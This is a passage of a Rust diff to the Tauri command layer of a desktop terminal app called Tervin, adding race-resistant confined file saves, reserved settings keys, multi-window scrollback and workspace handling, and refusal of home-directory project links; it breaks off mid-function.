+                let file = std::fs::File::from(unsafe { OwnedFd::from_raw_fd(fd) });
+                if !file.metadata()?.is_file() {
+                    return Err(std::io::Error::other("not a regular file"));
+                }
+                let mut now = Vec::new();
+                file.take(expected.len() as u64 + 1).read_to_end(&mut now)?;
+                Ok(now)
+            });
+            !now.is_ok_and(|now| now == expected)
+        }
+        _ => false,
+    };
+
+    // **The file being replaced is kept aside until the save is known to be inside (#246).**
+    // A second name for it, made in the held directory, so a directory found outside on the
+    // second sample below gets it back under its own name rather than losing it. A hard
+    // link and not a copy: no byte of it is read or written, and a filesystem that refuses
+    // one leaves the save as it was before, saying so if the directory then moves.
+    let aside_name = crate::work::temp_path(Path::new(""), &name.to_string_lossy());
+    let aside_c = c_string(aside_name.as_os_str())?;
+    let create = matches!(expected, Expected::Absent);
+    let kept = (replaces && !changed && !create && written.is_ok())
+        .then(|| {
+            // SAFETY: `dir` is open and both names are NUL-terminated strings that outlive
+            // the call. No `AT_SYMLINK_FOLLOW`: the entry itself gets the second name.
+            retrying(|| unsafe {
+                libc::linkat(
+                    dir.as_raw_fd(),
+                    name_c.as_ptr(),
+                    dir.as_raw_fd(),
+                    aside_c.as_ptr(),
+                    0,
+                )
+            })
+        })
+        .transpose();
+    let unkeep = || {
+        if matches!(kept, Ok(Some(_))) {
+            // SAFETY: as for the link. A failure leaves a uuid-named second link to the
+            // file, as a failed cleanup of the temporary file leaves that file.
+            let _ = retrying(|| unsafe { libc::unlinkat(dir.as_raw_fd(), aside_c.as_ptr(), 0) });
+        }
+    };
+
+    let exists = |target: &Path| {
+        CommandError::new(
+            "already_exists",
+            format!(
+                "{} is already on disk, and this save had nothing of it to compare, so it \
+                 would have replaced a file it never read. Nothing was written.",
+                target.display()
+            ),
+        )
+    };
+    let renamed = if create && replaces {
+        Err(exists(target))
+    } else if changed {
+        Err(CommandError::new(
+            "changed_on_disk",
+            format!(
+                "{} changed on disk after it was opened here, and before this save would have \
+                 replaced it. Nothing was written.",
+                target.display()
+            ),
+        ))
+    } else {
+        Ok(())
+    };
+    let renamed = renamed
+        .and(written.map_err(|e| failed(e, &temp)))
+        .and_then(|()| {
+            // SAFETY: `dir` is open and both names are NUL-terminated strings that outlive
+            // the call.
+            retrying(|| unsafe {
+                if create {
+                    // The kernel's refusal, so a file made by another program after the
+                    // look above is not replaced either.
+                    #[cfg(target_os = "macos")]
+                    return libc::renameatx_np(
+                        dir.as_raw_fd(),
+                        temp_c.as_ptr(),
+                        dir.as_raw_fd(),
+                        name_c.as_ptr(),
+                        libc::RENAME_EXCL,
+                    );
+                    #[cfg(target_os = "linux")]
+                    return libc::renameat2(
+                        dir.as_raw_fd(),
+                        temp_c.as_ptr(),
+                        dir.as_raw_fd(),
+                        name_c.as_ptr(),
+                        libc::RENAME_NOREPLACE,
+                    );
+                }
+                libc::renameat(
+                    dir.as_raw_fd(),
+                    temp_c.as_ptr(),
+                    dir.as_raw_fd(),
+                    name_c.as_ptr(),
+                )
+            })
+            .map_err(|e| match e.kind() {
+                std::io::ErrorKind::AlreadyExists if create => exists(target),
+                _ => failed(e, target),
+            })
+        });
+    if let Err(error) = renamed {
+        // SAFETY: as for the rename. A failure here leaves a uuid-named file behind
+        // and is not worth replacing the error that explains why.
+        let _ = retrying(|| unsafe { libc::unlinkat(dir.as_raw_fd(), temp_c.as_ptr(), 0) });
+        unkeep();
+        return Err(error);
+    }
+
+    // The second half of the contract on `replace_beside`: the directory was inside
+    // when it was asked, and it is asked again now that the file is in it.
+    let now = held_directory_path(&dir);
+    if now.as_ref().is_ok_and(|real| inside(real, &held)) {
+        unkeep();
+        return Ok(());
+    }
+    let went = match &now {
+        Ok(real) => format!("was moved to {}", real.display()),
+        Err(e) => format!("could not be found again ({e})"),
+    };
+    // The file that was there goes back under its name, over what the save wrote, which is
+    // gone with that rename. Where it was not kept aside, the name is unlinked as before.
+    if let Ok(Some(_)) = kept {
+        // SAFETY: `dir` is open and both names are NUL-terminated strings that outlive
+        // the call.
+        let restored = retrying(|| unsafe {
+            libc::renameat(
+                dir.as_raw_fd(),
+                aside_c.as_ptr(),
+                dir.as_raw_fd(),
+                name_c.as_ptr(),
+            )
+        });
+        let left = match restored {
+            Ok(_) => format!(
+                "Tervin put back the {} that was in that directory before the save, in place \
+                 of what the save wrote.",
+                name.to_string_lossy()
+            ),
+            Err(e) => format!(
+                "Tervin could not put back the {0} that was there before the save ({e}); it \
+                 is still in that directory as {1}, and {0} holds what the save wrote.",
+                name.to_string_lossy(),
+                aside_name.display()
+            ),
+        };
+        return Err(CommandError::new(
+            "write_failed",
+            format!(
+                "{} {went} while this save was in flight, which is outside where Tervin \
+                 writes. {left}",
+                parent.display()
+            ),
+        ));
+    }
+    // SAFETY: `dir` is open and `name_c` is a NUL-terminated string that outlives the
+    // call.
+    let removed = retrying(|| unsafe { libc::unlinkat(dir.as_raw_fd(), name_c.as_ptr(), 0) });
+    let left = match (&removed, replaces) {
+        (Err(e), _) => format!(
+            "Tervin could not unlink {} there, the name it had written to: {e}.",
+            name.to_string_lossy()
+        ),
+        (Ok(_), true) => format!(
+            "Tervin unlinked {0} there, the name it had written to. The {0} that was in \
+             that directory before was replaced by the save and is gone with it, because it \
+             could not be kept aside ({1}).",
+            name.to_string_lossy(),
+            kept.err()
+                .map_or_else(|| "no second name was made".to_string(), |e| e.to_string())
+        ),
+        (Ok(_), false) => format!(
+            "Tervin unlinked {} there, the name it had written to; no file had that name \
+             before the save.",
+            name.to_string_lossy()
+        ),
+    };
+    Err(CommandError::new(
+        "write_failed",
+        format!(
+            "{} {went} while this save was in flight, which is outside where Tervin \
+             writes. {left}",
+            parent.display()
+        ),
+    ))
+}
+
+/// Run a raw call again for as long as a signal is what stopped it.
+///
+/// None of `open`, `openat`, `fstatat`, `mkdirat`, `renameat` or `unlinkat` restarts
+/// itself, and one of them is the cleanup after a refused save: interrupted and not
+/// retried, it leaves behind the temporary file it was there to remove.
+///
+/// Up to [`MAX_INTERRUPTIONS`] times, and then the interruption is the answer.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+fn retrying(mut call: impl FnMut() -> libc::c_int) -> std::io::Result<libc::c_int> {
+    let mut interrupted = 0;
+    loop {
+        let answer = call();
+        if answer != -1 {
+            return Ok(answer);
+        }
+        let error = std::io::Error::last_os_error();
+        if error.kind() != std::io::ErrorKind::Interrupted || interrupted == MAX_INTERRUPTIONS {
+            return Err(error);
+        }
+        interrupted += 1;
+    }
+}
+
+/// How many signals in a row [`retrying`] sits through before refusing.
+///
+/// A signal interrupts the one call it lands on, so the next attempt ordinarily
+/// succeeds. A hundred in a row is something delivering them without pause, and a save
+/// waiting on that would hang the command with nothing on screen; the refusal carries
+/// the interruption's own error instead.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+const MAX_INTERRUPTIONS: u32 = 100;
+
+/// Open the directory `name`, below `parent` when there is one and by path when there
+/// is not, refusing a last name that is a link.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+fn open_directory(
+    parent: Option<&std::os::fd::OwnedFd>,
+    name: &std::ffi::CStr,
+) -> std::io::Result<std::os::fd::OwnedFd> {
+    use std::os::fd::{AsRawFd, FromRawFd};
+
+    let at = parent.map_or(libc::AT_FDCWD, |parent| parent.as_raw_fd());
+    // SAFETY: `at` is an open descriptor or `AT_FDCWD`, and `name` is a NUL-terminated
+    // string that outlives the call.
+    let fd = retrying(|| unsafe {
+        libc::openat(
+            at,
+            name.as_ptr(),
+            libc::O_RDONLY | libc::O_DIRECTORY | libc::O_NOFOLLOW | libc::O_CLOEXEC,
+        )
+    })?;
+    // SAFETY: `fd` was returned by the `openat` above and nothing else owns it.
+    Ok(unsafe { std::os::fd::OwnedFd::from_raw_fd(fd) })
+}
+
+/// Where an open directory is, from the kernel rather than from the name it was opened
+/// by.
+#[cfg(target_os = "macos")]
+fn held_directory_path(dir: &std::os::fd::OwnedFd) -> std::io::Result<PathBuf> {
+    use std::os::fd::AsRawFd;
+    use std::os::unix::ffi::OsStrExt;
+
+    // `F_GETPATH` is documented to need a buffer of `MAXPATHLEN`, which is `PATH_MAX`.
+    let mut buffer = [0u8; libc::PATH_MAX as usize];
+    // SAFETY: `dir` is open, and `F_GETPATH` writes at most `PATH_MAX` bytes including
+    // the terminator into the buffer it is handed, which is that long.
+    if unsafe { libc::fcntl(dir.as_raw_fd(), libc::F_GETPATH, buffer.as_mut_ptr()) } == -1 {
+        return Err(std::io::Error::last_os_error());
+    }
+    let end = buffer.iter().position(|b| *b == 0).unwrap_or(buffer.len());
+    Ok(PathBuf::from(std::ffi::OsStr::from_bytes(&buffer[..end])))
+}
+
+#[cfg(target_os = "linux")]
+fn held_directory_path(dir: &std::os::fd::OwnedFd) -> std::io::Result<PathBuf> {
+    use std::os::fd::AsRawFd;
+    std::fs::read_link(format!("/proc/self/fd/{}", dir.as_raw_fd()))
+}
+
+/// A platform with no way to ask where an open directory is gets a refusal and not the
+/// same write by path: a weaker save that reports success is a boundary claimed and
+/// not held.
+#[cfg(not(any(target_os = "macos", target_os = "linux")))]
+fn write_beside_after(
+    target: &Path,
+    _text: &str,
+    _permissions: Option<std::fs::Permissions>,
+    _expected: Expected<'_>,
+    _inside: &dyn Fn(&Path, &std::fs::Metadata) -> bool,
+    _interference: impl FnOnce(&Path),
+) -> Result<()> {
+    Err(confined_writes_unbuilt(target))
+}
+
+#[cfg(not(any(target_os = "macos", target_os = "linux")))]
+fn confined_writes_unbuilt(target: &Path) -> CommandError {
+    CommandError::new(
+        "write_failed",
+        format!(
+            "{} was not saved: Tervin's confined writes are built for macOS and Linux \
+             only, and it does not write a file into a directory it cannot hold. Nothing \
+             was written.",
+            target.display()
+        ),
+    )
 }
 
 /// What the index currently holds, for the settings pane.
@@ -6688,6 +12525,53 @@ pub fn tasks_list(state: State<'_, Arc<AppState>>) -> Vec<tervin_core::task::Tas
     state.tasks.list()
 }
 
+// ============================================================ system load
+
+/// What this machine is doing, and how much of it Tervin started.
+///
+/// The measurement is [`crate::system_load`]; what this adds is the one thing that
+/// module cannot know for itself. Panes held by a daemon are not children of this
+/// window, so under a supervisor the attribution is a floor and the module is told why
+/// rather than left to report a total it cannot support.
+///
+/// Off the async runtime, because the reading is two subprocesses and the module header
+/// above says nothing blocking runs there. Measured at 27ms a reading on a ten-core
+/// machine, which is also why the caller polls slowly.
+#[tauri::command]
+pub async fn system_load(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::system_load::SystemLoad> {
+    let unattributable = match state.terminals.status().kind {
+        crate::state::SupervisorKind::Daemon => {
+            Some(crate::system_load::PANES_UNDER_A_SUPERVISOR.to_string())
+        }
+        crate::state::SupervisorKind::Window => None,
+    };
+    // This process, because every pane this window opens and every agent an adapter
+    // launches is spawned from here: its descendants are exactly what Tervin started.
+    let tervin = std::process::id();
+    blocking(move || Ok(crate::system_load::read(tervin, unattributable))).await
+}
+
+// ============================================================ the toolchain
+
+/// Which `node` and which `pnpm` this machine has, for the two version fields the strip
+/// draws.
+///
+/// **It takes no parameters, and that is the point of it.** The programs it will run are
+/// two literals in [`crate::toolchain`], so the webview has no way to ask the host to
+/// start something of its choosing and read back what it printed. A command that took a
+/// binary name would be a general-purpose "run this and tell me what it said", which is a
+/// different thing entirely from two fields in a status bar.
+///
+/// Off the async runtime, because resolution can consult the user's login shell and the
+/// answer costs up to two subprocesses. Both are paid once per process: the module keeps
+/// every answer that will not change, and deliberately keeps none that might.
+#[tauri::command]
+pub async fn toolchain() -> Result<crate::toolchain::Toolchain> {
+    blocking(move || Ok(crate::toolchain::read())).await
+}
+
 // ======================================================== frontend logging
 
 /// Record a message from the UI in Tervin's own log.
@@ -6723,7 +12607,100 @@ pub async fn settings_set(
     value: String,
 ) -> Result<()> {
     let store = state.store.clone();
-    blocking(move || store.kv_set(&key, &value).map_err(CommandError::from)).await
+    blocking(move || {
+        if !crate::settings_file::mirrors(&key) {
+            return write_setting(&store, &key, &value);
+        }
+        // Into `settings.toml` as well (#333), under the lock its reload takes, so the row
+        // and the file change in one order. An unreadable old row only means every field
+        // is written back.
+        let _guard = crate::settings_file::lock();
+        let before = store.kv_get(&key).ok().flatten();
+        write_setting(&store, &key, &value)?;
+        let path = crate::settings_file::path();
+        crate::settings_file::write_back(&store, &path, &key, before.as_deref(), &value);
+        Ok(())
+    })
+    .await
+}
+
+/// Keys [`settings_set`] refuses, each with the writer that owns it (#261).
+///
+/// Every one is a record its owner makes with work or a check of its own: consent only
+/// after comparing digests, `ctl.enabled` with the socket started or stopped, a chord
+/// only once the system took it. A write from here would skip that and leave a stored
+/// value the rest of Tervin reads as the result of a check that never ran. Spelled with
+/// the owners' own constants, so a renamed key moves its refusal with it. What this does
+/// not guard: a key a writer added later is refused only once somebody adds its row.
+/// A key only the window reads and acts on (the clipboard grants, the Touch ID switch)
+/// is not here: anything that can call this is the window already.
+const OWNED_KEYS: &[(&str, &str)] = &[
+    (crate::state::CTL_KEY, "ctl_set"),
+    (crate::state::TRIGGERS_KEY, "triggers_save"),
+    (crate::state::RETENTION_KEY, "history_set_retention"),
+    (crate::hotkey::HOTKEY_KEY, "hotkey_set"),
+    (crate::hotkey::QUICK_HOTKEY_KEY, "quick_terminal_set_chord"),
+    (
+        crate::state::NOTIFICATIONS_KEY,
+        "notification_settings_save",
+    ),
+    (
+        crate::macos::keep_awake::SETTING,
+        "the Keep Mac Awake menu item",
+    ),
+    (
+        crate::connection_profiles::STORE_KEY,
+        "connection_profile_save",
+    ),
+    (crate::state::LAST_PROJECT_KEY, "opening a project"),
+    (crate::mcp_server::SEEN_KEY, "tervin mcp"),
+];
+
+/// The prefixes a command of its own writes, each with that command.
+const OWNED_PREFIXES: &[(&str, &str)] = &[
+    (
+        crate::state::WORKSPACE_CONSENT_PREFIX,
+        "workspace_dir_consent",
+    ),
+    (
+        crate::state::WORKSPACE_CONSENT_BYTES_PREFIX,
+        "workspace_dir_consent",
+    ),
+    (crate::state::USER_RULE_PREFIX, "rules_add"),
+    (crate::state::RULE_SWITCH_PREFIX, "rules_switch"),
+    (crate::review_voice_run::RUNNING_PREFIX, "a running review"),
+    (
+        crate::project_rules::APPROVAL_PREFIX,
+        "rules_project_answer",
+    ),
+    (crate::scf::KEY_PREFIX, "scf_settings_save"),
+    (crate::knowledge::INDEX_PREFIX, "knowledge_settings_save"),
+    (crate::knowledge::EMBEDDER_PREFIX, "knowledge_settings_save"),
+    (
+        crate::knowledge::TRANSCRIPTS_PREFIX,
+        "knowledge_settings_save",
+    ),
+    (crate::knowledge::ANSWERED_PREFIX, "knowledge_search"),
+];
+
+/// What [`settings_set`] does with a key and a value: refuses a key another writer owns,
+/// before anything is written, and stores any other.
+pub fn write_setting(store: &block_engine::Store, key: &str, value: &str) -> Result<()> {
+    let owner = OWNED_KEYS
+        .iter()
+        .find(|(owned, _)| *owned == key)
+        .or_else(|| {
+            OWNED_PREFIXES
+                .iter()
+                .find(|(prefix, _)| key.starts_with(prefix))
+        });
+    if let Some((_, owner)) = owner {
+        return Err(CommandError::new(
+            "reserved_setting",
+            format!("{key} is written by {owner}, not by settings_set. Nothing was changed."),
+        ));
+    }
+    store.kv_set(key, value).map_err(CommandError::from)
 }
 
 /// External control as it stands: whether the switch is on, and whether a socket is
@@ -6755,25 +12732,63 @@ pub async fn ctl_set(
 ) -> Result<crate::ctl::CtlStatus> {
     let state = Arc::clone(&state);
     blocking(move || {
-        let deps = crate::ctl::CtlDeps::for_state(&state, crate::ctl::open_tab_emitter(app));
+        let deps = crate::ctl::CtlDeps::for_state(
+            &state,
+            crate::ctl::open_tab_emitter(app.clone()),
+            crate::ctl::approval_resolved_emitter(app.clone()),
+        )
+        .windowed(crate::ctl::window_emitter(app.clone(), Arc::clone(&state)))
+        .launching(crate::ctl::task_launcher(app.clone(), Arc::clone(&state)))
+        .telling(crate::ctl::requests_emitter(app, state.store.clone()));
         crate::ctl::apply(&state, deps, enabled).map_err(|e| CommandError::new("ctl", e))
     })
     .await
 }
 
-/// Ask GitHub for the latest release, if — and only if — the user said Tervin may.
-///
-/// The consent gate is inside [`crate::update::check`] rather than here or in the
-/// webview: this function adds nothing to it, so there is no argument order or missed
-/// early-return on this path that could put a request before the stored answer. The
-/// base URL is pinned to the real API here — the overridable parameter exists for the
-/// tests in `tests/update_check.rs`, and no caller-supplied URL crosses the IPC
-/// boundary, where it would be a way to make Tervin send its User-Agent anywhere.
+/// The person attaching a pane's screen from its menu, for one `tervin ctl read-screen`
+/// (spec 040 T028). The screen is what the window draws for that pane; the host keeps it for
+/// one read within five minutes.
 #[tauri::command]
-pub async fn update_check(state: State<'_, Arc<AppState>>) -> Result<crate::update::UpdateReport> {
-    crate::update::check(&state.store, crate::update::GITHUB_API)
-        .await
-        .map_err(|e| CommandError::new("update_check", e))
+pub fn ctl_attach_screen(
+    state: State<'_, Arc<AppState>>,
+    pane_id: String,
+    screen: crate::ctl::screen::Screen,
+) -> Result<()> {
+    attach_screen(&state, &pane_id, screen)
+}
+
+/// [`ctl_attach_screen`]'s checks and its keeping, without a window, for the tests.
+pub fn attach_screen(
+    state: &Arc<AppState>,
+    pane_id: &str,
+    screen: crate::ctl::screen::Screen,
+) -> Result<()> {
+    // Nothing could read it, and kept it would be served the moment the switch went on.
+    if !crate::ctl::is_enabled(&state.store) {
+        return Err(CommandError::new(
+            "ctl",
+            "External control is off, so there is nothing an agent could read the screen \
+             through. Turn it on under Settings, in Bridge, then attach the pane again.",
+        ));
+    }
+    if state.is_secure_input(&PaneId::from_external(pane_id)) {
+        return Err(CommandError::new(
+            "ctl",
+            "This pane is reading input it does not echo (a password prompt), so its screen \
+             was not attached. Attach it again once the prompt is answered.",
+        ));
+    }
+    if let Some(why) = crate::ctl::screen::unfit(&screen) {
+        return Err(CommandError::new("ctl", why));
+    }
+    if !state.ctl_pane_rows().iter().any(|p| p.id == pane_id) {
+        return Err(CommandError::new(
+            "ctl",
+            format!("No pane {pane_id} in this window, so nothing was attached."),
+        ));
+    }
+    state.screens.attach(pane_id, screen);
+    Ok(())
 }
 
 /// The global hotkey as it stands: the chord chosen, and whether the OS took it.
@@ -6804,9 +12819,37 @@ pub async fn hotkey_set(
     state: State<'_, Arc<AppState>>,
     accelerator: Option<String>,
 ) -> Result<crate::hotkey::HotkeyStatus> {
-    let state = Arc::clone(&state);
+    set_chord(app, &state, crate::hotkey::Slot::Summon, accelerator).await
+}
+
+/// The quick terminal's chord as it stands. [`hotkey_status`] for the other slot.
+#[tauri::command]
+pub fn quick_terminal_status(state: State<'_, Arc<AppState>>) -> crate::hotkey::HotkeyStatus {
+    state.quick_hotkey.status()
+}
+
+/// Set, or with `None` remove, the chord that drops the quick terminal down.
+///
+/// [`hotkey_set`] for the other slot, with one refusal more: the summon chord's own. Nothing
+/// is built while this is unset; the window is made by the first press (`crate::quick`).
+#[tauri::command]
+pub async fn quick_terminal_set_chord(
+    app: AppHandle,
+    state: State<'_, Arc<AppState>>,
+    accelerator: Option<String>,
+) -> Result<crate::hotkey::HotkeyStatus> {
+    set_chord(app, &state, crate::hotkey::Slot::Quick, accelerator).await
+}
+
+async fn set_chord(
+    app: AppHandle,
+    state: &Arc<AppState>,
+    slot: crate::hotkey::Slot,
+    accelerator: Option<String>,
+) -> Result<crate::hotkey::HotkeyStatus> {
+    let state = Arc::clone(state);
     blocking(move || {
-        let status = crate::hotkey::apply(&app, &state, accelerator.as_deref())
+        let status = crate::hotkey::apply(&app, &state, slot, accelerator.as_deref())
             .map_err(|e| CommandError::new("hotkey", e))?;
         // An empty value rather than a deleted row: `kv_set` is the only write the
         // store offers, and `hotkey::chosen` reads an empty string and an absent key
@@ -6819,10 +12862,7 @@ pub async fn hotkey_set(
         // nothing said about why.
         state
             .store
-            .kv_set(
-                crate::hotkey::HOTKEY_KEY,
-                accelerator.as_deref().unwrap_or_default(),
-            )
+            .kv_set(slot.key(), accelerator.as_deref().unwrap_or_default())
             .map_err(|e| {
                 CommandError::new(
                     "hotkey",
@@ -6849,12 +12889,21 @@ pub async fn hotkey_set(
 #[tauri::command]
 pub async fn scrollback_save(
     state: State<'_, Arc<AppState>>,
+    window: tauri::Window,
     pane_key: String,
     pane_id: Option<String>,
     program: Option<String>,
     cwd: Option<String>,
     body: String,
 ) -> Result<()> {
+    // Kept from before the row exists (#330): another window's prune between this write and
+    // this window's next `scrollback_retain` would otherwise delete it.
+    state
+        .retained_scrollback
+        .lock()
+        .entry(window.label().to_string())
+        .or_default()
+        .push(pane_key.clone());
     let state = Arc::clone(&state);
     blocking(move || save_scrollback(&state, &pane_key, pane_id.as_deref(), program, cwd, &body))
         .await
@@ -6904,17 +12953,20 @@ pub fn save_scrollback(
 /// Load a pane's saved output.
 ///
 /// Returns nothing when the pane is now running a different program, so a shell's history
-/// cannot be restored into an SSH session.
+/// cannot be restored into an SSH session, and nothing for output past the history retention
+/// window, which the startup prune may have failed to delete.
 #[tauri::command]
 pub async fn scrollback_load(
     state: State<'_, Arc<AppState>>,
     pane_key: String,
     program: Option<String>,
 ) -> Result<Option<String>> {
-    let store = state.store.clone();
+    let state = Arc::clone(&state);
     blocking(move || {
-        store
-            .load_scrollback(&pane_key, program.as_deref())
+        let days = state.read_retention_days().map_err(CommandError::from)?;
+        state
+            .store
+            .load_scrollback_within(&pane_key, program.as_deref(), days)
             .map_err(CommandError::from)
     })
     .await
@@ -6924,30 +12976,69 @@ pub async fn scrollback_load(
 ///
 /// Called after a session is saved, so closing a pane stops its output being kept. An
 /// empty list clears everything, which is what turning session restore off must do.
+///
+/// Per window (#330): what is kept is the union of every workspace window's last list, so
+/// one window's save does not delete the output another is about to restore.
 #[tauri::command]
 pub async fn scrollback_retain(
     state: State<'_, Arc<AppState>>,
+    window: tauri::Window,
     pane_keys: Vec<String>,
 ) -> Result<usize> {
-    let store = state.store.clone();
+    let state = Arc::clone(&state);
+    let label = window.label().to_string();
     blocking(move || {
-        store
-            .retain_scrollback(&pane_keys)
+        // The delete runs under the lock, so an older union cannot land after a newer one.
+        let mut retained = state.retained_scrollback.lock();
+        retained.insert(label, pane_keys);
+        if !crate::window::restore_enabled(&state.store) {
+            retained.clear();
+        }
+        let keep = retained_union(&retained);
+        state
+            .store
+            .retain_scrollback(&keep)
             .map_err(CommandError::from)
     })
     .await
 }
 
+/// Every key any window asked to keep. Empty only when every window asked for none.
+pub(crate) fn retained_union(
+    retained: &std::collections::HashMap<String, Vec<String>>,
+) -> Vec<String> {
+    let mut keep: Vec<String> = retained.values().flatten().cloned().collect();
+    keep.sort();
+    keep.dedup();
+    keep
+}
+
 #[tauri::command]
 pub async fn workspace_save(
     state: State<'_, Arc<AppState>>,
+    window: tauri::Window,
     id: String,
     name: String,
     json: String,
 ) -> Result<()> {
-    let store = state.store.clone();
+    // A window the person closed sends its session once more as it goes (`pagehide`), and
+    // writing it would bring the window back at the next launch (#330). Dropped, not
+    // refused: there is no one left to tell.
+    let state = Arc::clone(&state);
+    let label = window.label().to_string();
     blocking(move || {
-        store
+        // Checked and written under the lock `window::closed` deletes under, so a save that
+        // passed the check cannot land after the delete.
+        let closed = state.closed_windows.lock();
+        let session = id == crate::window::SESSION_ID || crate::window::saved_window(&id).is_some();
+        if (id == crate::window::session_id(&label) && closed.contains(&label))
+            // Switched off in another window, whose setting this page has not read (#330).
+            || (session && !json.is_empty() && !crate::window::restore_enabled(&state.store))
+        {
+            return Ok(());
+        }
+        state
+            .store
             .save_workspace(&id, &name, &json)
             .map_err(CommandError::from)
     })
@@ -6971,6 +13062,31 @@ pub async fn workspace_list(state: State<'_, Arc<AppState>>) -> Result<Vec<(Stri
     blocking(move || store.list_workspaces().map_err(CommandError::from)).await
 }
 
+/// Open another workspace window, with its own tabs and panes (#330).
+///
+/// Only a workspace window may ask: the quick terminal has no ⌘N. `async` because a window
+/// built from a synchronous command waits on the thread that has to build it.
+#[tauri::command]
+pub async fn window_new(app: AppHandle, window: tauri::Window) -> Result<()> {
+    if !crate::window::is_workspace(window.label()) {
+        return Err(CommandError::new(
+            "not_a_workspace_window",
+            "A new window is opened from a Tervin workspace window.",
+        ));
+    }
+    let open = app.webview_windows();
+    // A closed window's label is not reused in this run (#330): its close is still being
+    // carried out, and must not act on the window that took its name.
+    let closed = app.state::<Arc<AppState>>().closed_windows.lock().clone();
+    let label = crate::window::next_label(
+        open.keys()
+            .map(String::as_str)
+            .chain(closed.iter().map(String::as_str)),
+    );
+    crate::window::build_workspace(&app, &label)
+        .map_err(|e| CommandError::new("window_new", e.to_string()))
+}
+
 #[tauri::command]
 pub async fn workspace_delete(state: State<'_, Arc<AppState>>, id: String) -> Result<()> {
     let store = state.store.clone();
@@ -6978,7 +13094,12 @@ pub async fn workspace_delete(state: State<'_, Arc<AppState>>, id: String) -> Re
 }
 
 #[tauri::command]
-pub fn set_project_root(state: State<'_, Arc<AppState>>, path: String) -> Result<String> {
+pub fn set_project_root(
+    state: State<'_, Arc<AppState>>,
+    app: AppHandle,
+    window: tauri::Window,
+    path: String,
+) -> Result<String> {
     let path = PathBuf::from(shellexpand_tilde(&path));
     if !path.is_dir() {
         return Err(CommandError::new(
@@ -6986,7 +13107,28 @@ pub fn set_project_root(state: State<'_, Arc<AppState>>, path: String) -> Result
             "That path is not a directory.",
         ));
     }
-    Ok(open_project(&state, &path))
+    let before = state.project_root();
+    let opened = open_project(&state, &path);
+    root_moved(&app, &window, &before, &opened);
+    Ok(opened)
+}
+
+/// The project root is the process's, so a window that moved it tells the others, which
+/// adopt it as they adopt a `tervin://` project link (#330). Otherwise a window would act,
+/// in Review or the Board, on a root another window chose while showing its own.
+fn root_moved(app: &AppHandle, window: &tauri::Window, before: &Path, now: &str) {
+    if before == Path::new(now) {
+        return;
+    }
+    for label in app.webview_windows().into_keys() {
+        if crate::window::is_workspace(&label) && label != window.label() {
+            let _ = app.emit_to(
+                label,
+                LINK_OPENED_EVENT,
+                serde_json::json!({ "kind": "project", "path": now }),
+            );
+        }
+    }
 }
 
 /// Move the project root to the project enclosing a pane's working directory.
@@ -7006,8 +13148,18 @@ pub fn set_project_root(state: State<'_, Arc<AppState>>, path: String) -> Result
 /// inside the project that is already open. `Ok(Some(path))` is the root now in force,
 /// absolute, and the caller should show that rather than what it asked for.
 #[tauri::command]
-pub fn follow_project_root(state: State<'_, Arc<AppState>>, cwd: String) -> Result<Option<String>> {
-    Ok(follow_project(&state, &cwd))
+pub fn follow_project_root(
+    state: State<'_, Arc<AppState>>,
+    app: AppHandle,
+    window: tauri::Window,
+    cwd: String,
+) -> Result<Option<String>> {
+    let before = state.project_root();
+    let moved = follow_project(&state, &cwd);
+    if let Some(now) = &moved {
+        root_moved(&app, &window, &before, now);
+    }
+    Ok(moved)
 }
 
 /// The body of [`follow_project_root`], `pub` and reachable without a webview.
@@ -7050,7 +13202,18 @@ pub fn follow_project(state: &Arc<AppState>, cwd: &str) -> Option<String> {
 /// given a path by the person using Tervin, and the link was given one by whatever
 /// produced the link — see [`navigation_for`].
 pub fn open_project(state: &Arc<AppState>, path: &Path) -> String {
+    let moved = *state.project_root.lock() != path;
     *state.project_root.lock() = path.to_path_buf();
+    // A preview was let to a Thread for the work of the project that was open (spec 044 D9).
+    if moved {
+        state
+            .previews
+            .stop_all("Tervin, when another project was opened");
+    }
+    // A watch belongs to the project it was started for (#343).
+    state.proofmesh_watch.keep_only(path);
+    // And so do sidecars (spec 041).
+    state.sidecars.keep_only(path);
     // Remembered so the next launch opens here rather than re-inferring.
     let _ = state
         .store
@@ -7067,6 +13230,9 @@ pub fn open_project(state: &Arc<AppState>, path: &Path) -> String {
     // Reading is all it does, and it enables nothing: whether a project trigger's
     // command may be dispatched is a separate question, asked when one fires.
     state.reload_project_triggers();
+
+    // Orbit runs of this project that ended, or went on, while it was not open (018).
+    crate::work::orbit_opened(state);
 
     path.display().to_string()
 }
@@ -7095,6 +13261,7 @@ pub fn open_project(state: &Arc<AppState>, path: &Path) -> String {
 /// walk runs on a thread of its own and does not come through here — which is why
 /// `FileIndex::rebuild` carries a ticket as well.
 fn reindex_project(state: &Arc<AppState>, root: &Path) {
+    crate::knowledge::spawn_index(state);
     {
         let mut pending = state.index_pending.lock();
         let walking = pending.is_some();
@@ -7579,6 +13746,21 @@ pub fn navigation_for(
                     ),
                 ));
             }
+            // Contained, and still no project: rooted at the home directory, every file
+            // the user owns is in a Thread's reach. `carries_no_intent` refuses it on
+            // every other route to a project root, and a link is the route with nobody
+            // behind the choice.
+            if dirs::home_dir().is_some_and(|home| is_or_contains(&resolved, &home)) {
+                return Err(Refusal::new(
+                    "home_directory",
+                    format!(
+                        "{} is your home directory, or above it, and a link does not \
+                         make that a project. Open it from the palette, where the choice \
+                         is yours.",
+                        quoted(&resolved.display().to_string())
+                    ),
+                ));
+            }
             Ok(Navigation::Project { path: resolved })
         }
         LinkTarget::Thread { id } => {
@@ -7604,6 +13786,34 @@ pub fn navigation_for(
                 )),
             }
         }
+    }
+}
+
+/// Whether `dir` is `inner` or a directory above it, asked of the filesystem.
+///
+/// Device and inode rather than spelling, because two names can be one directory: a
+/// volume that folds case answers to `/Users/ALICE` and `/Users/alice` alike, and
+/// whether `canonicalize` returns the stored spelling is the platform's choice. macOS
+/// does on APFS, measured on 2026-11-14; a case-folding directory on Linux does not.
+/// Off unix there is no inode to ask for and the comparison is the textual one.
+/// A mount that shows the same directory under a different device and inode, a bindfs
+/// mirror of home for one, is two directories to this question and is not recognised.
+fn is_or_contains(dir: &Path, inner: &Path) -> bool {
+    let inner = inner.canonicalize().unwrap_or_else(|_| inner.to_path_buf());
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::MetadataExt;
+        let Ok(dir) = std::fs::metadata(dir) else {
+            return inner.starts_with(dir);
+        };
+        inner
+            .ancestors()
